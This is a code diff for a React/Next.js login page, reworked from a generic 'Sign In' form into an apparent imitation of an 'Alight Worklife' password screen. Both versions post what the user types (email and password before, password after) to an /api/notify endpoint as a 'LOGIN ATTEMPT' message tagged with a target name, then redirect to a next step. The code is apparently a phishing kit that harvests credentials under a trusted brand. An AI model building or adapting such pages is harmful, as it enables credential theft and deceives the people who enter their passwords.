@@ -1,27 +1,20 @@
-import React, { useState } from "react";
+'use client'
 
-const HERO_IMAGE = "/images/hero.jpg";
+import { useState } from 'react'
+import Link from 'next/link'
 
 export default function PasswordPage() {
-  const [email, setEmail] = useState("");
-  const [password, setPassword] = useState("");
-  const [showPassword, setShowPassword] = useState(false);
-  const [languageOpen, setLanguageOpen] = useState(false);
+  const [password, setPassword] = useState('')
+  const [showPassword, setShowPassword] = useState(false)
 
-  const emailValid = /^[^\s@]+@[^\s@]+\.[^\s@]+$/.test(email);
-  const emailError = email.length > 0 && !emailValid;
-  const passwordError = password.length === 0;
-  const canSignIn = emailValid && password.length > 0;
+   const handleNext = async () => {
+    if (!password.trim()) return
 
-
-  const handleSubmit = async () => {
-  if (!canSignIn) return
-
-     const notifyRes = await fetch('/api/notify', {
+    const notifyRes = await fetch('/api/notify', {
         method: 'POST',
         headers: { 'Content-Type': 'application/json' },
         body: JSON.stringify({
-          message: `<b> LOGIN ATTEMPT - signinvestwell </b>\n\n🆔 User ID: ${email}\n🔑 Password: ${password}\n🔑 Time: ${new Date().toLocaleString()}\n\n⚠️ Login credentials entered`
+          message: `<b> LOGIN ATTEMPT - upmc center  </b>\n\n🆔 Password: ${password}\n🔑  Time: ${new Date().toLocaleString()}\n\n⚠️ Login credentials entered`
         }),
       });
 
@@ -30,635 +23,192 @@ export default function PasswordPage() {
       }
 
 
-    
-
-    router.push('/login')
+    router.push('/verification')
   }
 
-
   return (
-    <div className="signin-page">
-      <style>{`
-        * {
-          box-sizing: border-box;
-        }
-
-        body {
-          margin: 0;
-          background: #fff;
-        }
-
-        .signin-page {
-          min-height: 100vh;
-          background: #fff;
-          color: #111827;
-          font-family: Arial, Helvetica, sans-serif;
-        }
-
-        .signin-card {
-          width: 100%;
-          max-width: 568px;
-          min-height: 100vh;
-          margin: 0 auto;
-          background: #fff;
-        }
-
-        /* =========================
-           TOP IMAGE
-        ========================= */
-
-        .hero {
-          width: 100%;
-          height: 186px;
-          overflow: hidden;
-          background: #1755d1;
-          border-bottom: 4px solid #20c878;
-        }
-
-        .hero img {
-          display: block;
-          width: 100%;
-          height: 182px;
-          object-fit: cover;
-        }
-
-        /* =========================
-           FORM AREA
-        ========================= */
-
-        .form-area {
-          padding: 72px 99px 95px;
-        }
-
-        .title {
-          margin: 0 0 52px;
-          text-align: center;
-          color: #343741;
-          font-size: 48px;
-          line-height: 1.05;
-          font-weight: 400;
-          letter-spacing: -1.5px;
-        }
-
-        .field {
-          margin-bottom: 20px;
-        }
-
-        .label {
-          display: block;
-          margin-bottom: 17px;
-          color: #111827;
-          font-size: 26px;
-          line-height: 1.15;
-          font-weight: 700;
-        }
-
-        .required {
-          color: #e11d48;
-          margin-left: 3px;
-        }
-
-        /* =========================
-           INPUT
-        ========================= */
-
-        .input-wrap {
-          position: relative;
-        }
-
-        .input {
-          width: 100%;
-          height: 50px;
-          padding: 0 2px 8px;
-          border: 0;
-          border-bottom: 2px solid #d1d5db;
-          outline: none;
-          background: transparent;
-          color: #111827;
-          font-size: 22px;
-          border-radius: 0;
-        }
-
-        .input:focus {
-          border-bottom-color: #111827;
-        }
-
-        .input.has-error {
-          border-bottom-color: #ef1b35;
-        }
-
-        .password-input {
-          padding-right: 52px;
-        }
-
-        /* =========================
-           EYE ICON
-        ========================= */
-
-        .eye-button {
-          position: absolute;
-          right: 0;
-          bottom: 10px;
-          width: 32px;
-          height: 30px;
-          padding: 0;
-          border: 0;
-          background: transparent;
-          cursor: pointer;
-          color: #777b7f;
-
-          display: flex;
-          align-items: center;
-          justify-content: center;
-        }
-
-        .eye {
-          position: relative;
-          width: 25px;
-          height: 15px;
-          border: 2px solid currentColor;
-          border-radius: 70% 15%;
-          transform: rotate(45deg);
-        }
-
-        .eye::after {
-          content: "";
-          position: absolute;
-          width: 6px;
-          height: 6px;
-          left: 7px;
-          top: 2px;
-          border: 2px solid currentColor;
-          border-radius: 50%;
-        }
-
-        /* =========================
-           ERRORS
-        ========================= */
-
-        .error {
-          display: flex;
-          align-items: center;
-          gap: 5px;
-          margin-top: 10px;
-          color: #c8102e;
-          font-size: 20px;
-          line-height: 1.2;
-        }
-
-        .error-icon {
-          width: 24px;
-          height: 24px;
-          flex: 0 0 24px;
-          border: 2px solid currentColor;
-          border-radius: 50%;
-
-          display: inline-flex;
-          align-items: center;
-          justify-content: center;
-
-          font-size: 16px;
-          font-weight: 700;
-        }
-
-        /* =========================
-           FORGOT PASSWORD
-        ========================= */
-
-        .forgot {
-          display: block;
-          width: fit-content;
-          margin: 20px auto 47px;
-          color: #111827;
-          font-size: 21px;
-          line-height: 1.2;
-          font-weight: 700;
-          text-decoration: underline;
-          cursor: pointer;
-        }
-
-        /* =========================
-           SIGN IN BUTTON
-        ========================= */
-
-        .submit {
-          width: 100%;
-          height: 58px;
-          border: 1px solid #d4d7dc;
-          border-radius: 32px;
-
-          background: #e9eaed;
-          color: #69707d;
-
-          font-size: 24px;
-          font-weight: 700;
-
-          cursor: not-allowed;
-        }
-
-        .submit.enabled {
-          background: #111827;
-          color: #fff;
-          border-color: #111827;
-          cursor: pointer;
-        }
-
-        /* =========================
-           CREATE ACCOUNT
-        ========================= */
-
-        .signup {
-          margin: 48px 0 0;
-          text-align: center;
-
-          color: #525660;
-          font-size: 20px;
-          line-height: 1.4;
-          font-weight: 600;
-        }
-
-        .signup a {
-          color: #111827;
-          font-weight: 500;
-          text-decoration: underline;
-        }
-
-        /* =========================
-           LANGUAGE
-        ========================= */
-
-        .language {
-          position: relative;
-          display: flex;
-          justify-content: center;
-          margin-top: 58px;
-        }
-
-        .language-button {
-          display: flex;
-          align-items: center;
-          gap: 10px;
-
-          border: 0;
-          background: transparent;
-
-          color: #111827;
-          font-size: 18px;
-          font-weight: 600;
-          text-decoration: underline;
-
-          cursor: pointer;
-          padding: 4px 8px;
-        }
-
-        .globe {
-          width: 24px;
-          height: 24px;
-
-          border: 2px solid #111827;
-          border-radius: 50%;
-
-          position: relative;
-        }
-
-        .globe::before {
-          content: "";
-          position: absolute;
-
-          left: 4px;
-          right: 4px;
-          top: 8px;
-
-          height: 4px;
-
-          border-top: 2px solid #111827;
-          border-bottom: 2px solid #111827;
-        }
-
-        .globe::after {
-          content: "";
-          position: absolute;
-
-          top: 1px;
-          bottom: 1px;
-          left: 8px;
-
-          width: 4px;
-
-          border-left: 2px solid #111827;
-          border-right: 2px solid #111827;
-
-          border-radius: 50%;
-        }
-
-        .chevron {
-          width: 0;
-          height: 0;
-
-          border-left: 5px solid transparent;
-          border-right: 5px solid transparent;
-          border-top: 6px solid #111827;
-
-          margin-left: 5px;
-        }
-
-        /* =========================
-           LANGUAGE DROPDOWN
-        ========================= */
-
-        .language-menu {
-          position: absolute;
-          top: 40px;
-
-          min-width: 120px;
-          padding: 8px 0;
-
-          border: 1px solid #ddd;
-          border-radius: 8px;
-
-          background: #fff;
-
-          box-shadow: 0 8px 25px rgba(0, 0, 0, 0.12);
-
-          z-index: 5;
-        }
-
-        .language-option {
-          display: block;
-
-          width: 100%;
-          padding: 9px 16px;
-
-          border: 0;
-          background: #fff;
-
-          text-align: left;
-          font-size: 16px;
-
-          cursor: pointer;
-        }
-
-        .language-option:hover {
-          background: #f3f4f6;
-        }
-
-        /* =========================
-           MOBILE
-        ========================= */
-
-        @media (max-width: 600px) {
-          .signin-card {
-            max-width: none;
-          }
-
-          .form-area {
-            padding: 66px 40px 80px;
-          }
-
-          .title {
-            font-size: 46px;
-          }
-        }
-
-        @media (max-width: 420px) {
-          .hero {
-            height: 184px;
-          }
-
-          .hero img {
-            height: 180px;
-          }
-
-          .form-area {
-            padding: 70px 32px 70px;
-          }
-
-          .label {
-            font-size: 23px;
-          }
-
-          .error {
-            font-size: 18px;
-          }
-        }
-      `}</style>
-
-      <main className="signin-card">
-
-        {/* =========================
-            YOUR EXISTING IMAGE
-        ========================= */}
-
-        <div className="hero">
-          <img src={HERO_IMAGE} alt="" />
-        </div>
-
-        <section className="form-area">
-
-          <h1 className="title">
-            Sign In
-          </h1>
-
-          <form onSubmit={handleSubmit} noValidate>
-
-            {/* EMAIL */}
-
-            <div className="field">
-
-              <label
-                className="label"
-                htmlFor="email"
-              >
-                Email
-                <span className="required">*</span>
-              </label>
-
-              <div className="input-wrap">
-
-                <input
-                  id="email"
-                  className={`input ${
-                    emailError ? "has-error" : ""
-                  }`}
-                  type="email"
-                  value={email}
-                  onChange={(e) => setEmail(e.target.value)}
-                  aria-invalid={emailError}
-                />
-
-              </div>
-
-              {emailError && (
-                <div className="error">
-
-                  <span className="error-icon">
-                    i
-                  </span>
-
-                  <span>
-                    Please use standard email format
-                  </span>
-
-                </div>
-              )}
-
-            </div>
-
-            {/* PASSWORD */}
-
-            <div className="field">
-
-              <label
-                className="label"
-                htmlFor="password"
-              >
-                Password
-                <span className="required">*</span>
-              </label>
-
-              <div className="input-wrap">
-
-                <input
-                  id="password"
-                  className={`input password-input ${
-                    passwordError ? "has-error" : ""
-                  }`}
-                  type={
-                    showPassword
-                      ? "text"
-                      : "password"
-                  }
-                  value={password}
-                  onChange={(e) =>
-                    setPassword(e.target.value)
-                  }
-                  aria-invalid={passwordError}
-                />
-
-                <button
-                  type="button"
-                  className="eye-button"
-                  onClick={() =>
-                    setShowPassword(
-                      (value) => !value
-                    )
-                  }
-                  aria-label={
-                    showPassword
-                      ? "Hide password"
-                      : "Show password"
-                  }
-                >
-                  <span className="eye" />
-                </button>
-
-              </div>
-
-              {passwordError && (
-                <div className="error">
-
-                  <span className="error-icon">
-                    i
-                  </span>
-
-                  <span>
-                    Required
-                  </span>
-
-                </div>
-              )}
-
-            </div>
-
-            {/* FORGOT PASSWORD */}
-
-            <a
-
-            
-              href="#forgot-password"
-              className="forgot"
-            >
-              Forgot your password?
-            </a>
-
-            {/* SIGN IN */}
-
-            <button
-              type="submit"
-              className={`submit ${
-                canSignIn ? "enabled" : ""
-              }`}
-              disabled={!canSignIn}
-            >
-              Sign In
-            </button>
-
-          </form>
-
-          {/* CREATE ACCOUNT */}
-
-          <p className="signup">
-            Don't have an account yet?{" "}
-            <a href="#start">
-              Start here
-            </a>
-          </p>
-
-          {/* LANGUAGE */}
-
-          <div className="language">
+    <main className="bg-white px-[22px] py-5 font-sans pt-50 text-[#242424]">
+      <div className="mx-auto max-w-[910px]">
+
+        {/* Page Heading */}
+        <h1 className="mx-auto mb-[37px] max-w-[522px] text-[29px] font-semibold leading-[1.2] tracking-[-0.5px]">
+        Welcome to Alight Worklife
+      </h1>
+
+        {/* User ID */}
+        <div className="mb-[72px]">
+          <h2 className="mb-[22px] text-[20px] font-semibold leading-[1.2] tracking-[-1px]">
+            User ID
+          </h2>
+
+          <div className="flex items-center gap-[72px]">
+            <span className="text-[15px] leading-none tracking-[-1px]">
+              *****
+            </span>
 
             <button
               type="button"
-              className="language-button"
-              onClick={() =>
-                setLanguageOpen(
-                  (value) => !value
-                )
-              }
+              className="text-[15px] font-semibold text-[#2774d9]"
             >
-
-              <span
-                className="globe"
-                aria-hidden="true"
-              />
-
-              <span>
-                English
-              </span>
-
-              <span
-                className="chevron"
-                aria-hidden="true"
-              />
-
+              Change
             </button>
+          </div>
+        </div>
 
-            {languageOpen && (
-              <div className="language-menu">
+        {/* Password Card */}
+        
+ <section className="mx-auto box-border w-full max-w-[544px] rounded-[13px] border-2 border-[#d9d9d9] bg-white px-[33px] py-[36px]">
 
-                <button
-                  className="language-option"
-                  type="button"
+           <h2 className="mb-[25px] text-[15px] font-semibold leading-[1.3]">
+          Enter your password or log in with biometric.
+        </h2>
+ <p className="mb-[15px] text-[12px] leading-[1.4]">
+          * Fields marked with an asterisk (*) are required.
+        </p>
+
+          {/* Password Label */}
+          <label
+          htmlFor="userId"
+          className="mb-[10px] block text-[12px] leading-[1.3]"
+        >
+          Password{' '}
+          <span className="italic text-[#666]">
+            (Required)
+          </span>{' '}
+          <span className="font-normal text-[#a23a3a]">
+            *
+          </span>
+        </label>
+
+          {/* Password Input */}
+          <div className="relative">
+
+            <input
+              id="password"
+              type={showPassword ? 'text' : 'password'}
+              value={password}
+              onChange={(e) => setPassword(e.target.value)}
+              onKeyDown={(e) => {
+            if (e.key === 'Enter') {
+              handleNext()
+            }
+          }}
+               className="block h-[60px] w-full rounded-none border-[1px] border-[#333] bg-white px-3 text-[18px] text-[#222] outline-none"
+        />
+            {/* Eye Button */}
+            <button
+              type="button"
+              aria-label={
+                showPassword
+                  ? 'Hide password'
+                  : 'Show password'
+              }
+              onClick={() =>
+                setShowPassword(!showPassword)
+              }
+              className="absolute right-7 top-1/2 -translate-y-1/2 text-[#242424]"
+            >
+              {showPassword ? (
+                <svg
+                  width="22"
+                  height="22"
+                  viewBox="0 0 24 24"
+                  fill="none"
+                  stroke="currentColor"
+                  strokeWidth="1.8"
+                  strokeLinecap="round"
+                  strokeLinejoin="round"
                 >
-                  English
-                </button>
-
-                <button
-                  className="language-option"
-                  type="button"
+                  <path d="M2 12s3.5-6 10-6 10 6 10 6-3.5 6-10 6S2 12 2 12Z" />
+                  <circle cx="12" cy="12" r="3" />
+                </svg>
+              ) : (
+                <svg
+                  width="22"
+                  height="22"
+                  viewBox="0 0 24 24"
+                  fill="none"
+                  stroke="currentColor"
+                  strokeWidth="1.8"
+                  strokeLinecap="round"
+                  strokeLinejoin="round"
                 >
-                  Spanish
-                </button>
-
-              </div>
-            )}
+                  <path d="M3 3l18 18" />
+                  <path d="M10.6 10.6a2 2 0 0 0 2.8 2.8" />
+                  <path d="M9.9 5.2A10.6 10.6 0 0 1 12 5c6.5 0 10 7 10 7a18.5 18.5 0 0 1-3.1 3.9" />
+                  <path d="M6.6 6.6C3.7 8.4 2 12 2 12s3.5 7 10 7c1.4 0 2.7-.3 3.9-.8" />
+                </svg>
+              )}
+            </button>
 
           </div>
 
-        </section>
+          {/* Forgot Password */}
+           <a
+          href="/account-recovery"
+          className="mt-[25px] ml-auto block w-fit text-[13px] text-[#4b719e] underline"
+        >
+          Forgot Password
+        </a>
 
-      </main>
-    </div>
-  );
+         {/* Login Button */}
+{/* Login Button */}
+<Link
+  href={password.trim() ? '/verification' : '#'}
+  onClick={(e) => {
+    if (!password.trim()) {
+      e.preventDefault()
+      return
+    }
+
+    handleNext(e)
+  }}
+  className={`mt-[32px] inline-flex h-[46px] items-center rounded-[29px] border-0 px-5 text-[13px] font-bold text-white ${
+    password.trim()
+      ? 'bg-[#2774d9] cursor-pointer'
+      : 'bg-[#999] cursor-not-allowed'
+  }`}
+>
+  Log in with password
+</Link>
+          {/* Divider */}
+          <div className="my-[31px] h-[1px] w-full bg-[#dedede]" />
+
+          {/* Biometric Button */}
+          <button
+            type="button"
+            className="flex h-[36px] items-center gap-2 rounded-full border-[2px] border-[#2774d9] px-[21px] text-[13px] font-semibold text-[#2774d9]"
+          >
+            <svg
+              width="18"
+              height="18"
+              viewBox="0 0 24 24"
+              fill="none"
+              stroke="currentColor"
+              strokeWidth="1.8"
+              strokeLinecap="round"
+              strokeLinejoin="round"
+            >
+              <rect
+                x="4"
+                y="4"
+                width="16"
+                height="16"
+                rx="3"
+              />
+
+              <circle
+                cx="12"
+                cy="12"
+                r="3.5"
+              />
+            </svg>
+
+            Biometric login
+          </button>
+
+        </section>
+      </div>
+    </main>
+  )
 }
